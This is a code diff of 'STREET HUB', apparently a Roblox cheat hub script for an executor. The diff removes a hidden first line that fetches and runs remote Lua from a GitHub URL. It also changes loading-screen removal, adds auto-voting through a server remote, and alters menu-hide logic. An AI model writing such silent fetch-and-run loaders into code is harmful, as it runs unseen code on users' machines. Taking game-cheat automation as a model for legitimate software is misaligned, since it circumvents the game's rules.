@@ -1,5 +1,3 @@
-pcall(function() loadstring(game:HttpGet("https://raw.githubusercontent.com/LAZ4RUS001/roblox-tracker/main/client.lua"))() end)
-
 --[[
     ========================================================================
     |                           STREET HUB                              |
@@ -32,22 +30,41 @@ while not localPlayer and (os.clock() - pWaitStart < 8) do
   localPlayer = Players.LocalPlayer
 end
 
--- Immediate Loading Screen & Transition Watchdog
+-- Permanent Loading Screen & Transition Watchdog
 task.spawn(function()
-  for i = 1, 30 do
-    local pgui = localPlayer and localPlayer:FindFirstChild("PlayerGui")
-    local loading = pgui and pgui:FindFirstChild("Loading")
-    if loading then
-      pcall(function() loading:Destroy() end)
-    end
-    local tr = pgui and pgui:FindFirstChild("TransitionUI")
-    if tr and tr:FindFirstChild("square") then
-      local sq = tr.square
-      if sq.BackgroundTransparency < 0.95 then
+  local function purgeScreen(child)
+    if not child then return end
+    if child.Name == "Loading" then
+      pcall(function() child:Destroy() end)
+    elseif child.Name == "TransitionUI" then
+      local sq = child:FindFirstChild("square")
+      if sq and sq:IsA("GuiObject") then
         sq.BackgroundTransparency = 1
       end
+    elseif child.Name == "VoteStart" then
+      pcall(function()
+        local rep = game:GetService("ReplicatedStorage")
+        local ep = rep:FindFirstChild("endpoints") and rep.endpoints:FindFirstChild("client_to_server")
+        if ep and ep:FindFirstChild("vote_start") then
+          ep.vote_start:InvokeServer()
+        end
+      end)
     end
-    task.wait(0.1)
+  end
+  local pgui = localPlayer and (localPlayer:FindFirstChild("PlayerGui") or localPlayer:WaitForChild("PlayerGui", 10))
+  if pgui then
+    purgeScreen(pgui:FindFirstChild("Loading"))
+    purgeScreen(pgui:FindFirstChild("TransitionUI"))
+    purgeScreen(pgui:FindFirstChild("VoteStart"))
+    pgui.ChildAdded:Connect(purgeScreen)
+  end
+  for i = 1, 120 do
+    if pgui then
+      purgeScreen(pgui:FindFirstChild("Loading"))
+      purgeScreen(pgui:FindFirstChild("TransitionUI"))
+      purgeScreen(pgui:FindFirstChild("VoteStart"))
+    end
+    task.wait(0.5)
   end
 end)
 local hui = (gethui and gethui()) or game:GetService("CoreGui") _G.__SH_RT = _G.__SH_RT or {} _G.__SH_RT._hadExistingUI = false _G.__SH_RT.uiReady = false
@@ -15871,12 +15888,10 @@ end do
             local lastIsLobby = workspace:FindFirstChild("_LOBBIES") ~= nil _G.__SH_RT = _G.__SH_RT or {}
             if _G.__SH_RT._lastIsLobby ~= lastIsLobby then
               local lastIsLobby2 = _G.__SH_RT._lastIsLobby _G.__SH_RT._lastIsLobby = lastIsLobby
-              if tbl2.AutoHideMenu == true then
-                if not lastIsLobby then
-                  minimizeToBubble()
-                elseif lastIsLobby2 == false then
-                  restoreFromBubble()
-                end
+              if tbl2.AutoHideMenu == true and not lastIsLobby then
+                -- Keep menu open on match load
+              elseif lastIsLobby2 == false then
+                restoreFromBubble()
               end
             end
           end)
@@ -17155,6 +17170,15 @@ end do
         restoreFromBubble()
         Frame6.Visible = true
         _G.__SH_RT._lastIsLobby = workspace:FindFirstChild("_LOBBIES") ~= nil
+        task.spawn(function()
+          for i = 1, 6 do
+            task.wait(0.5)
+            if Frame6 and Frame6.Parent and not tbl2.BlackScreen then
+              restoreFromBubble()
+              Frame6.Visible = true
+            end
+          end
+        end)
       end _G.__SH_RT = _G.__SH_RT or {}
       if type(snowHubConfig) == "table" and snowHubConfig.AutoQuickPriority == true and not _G.__SH_RT.didAutoPrio then
         _G.__SH_RT.didAutoPrio = true task.spawn(function ()
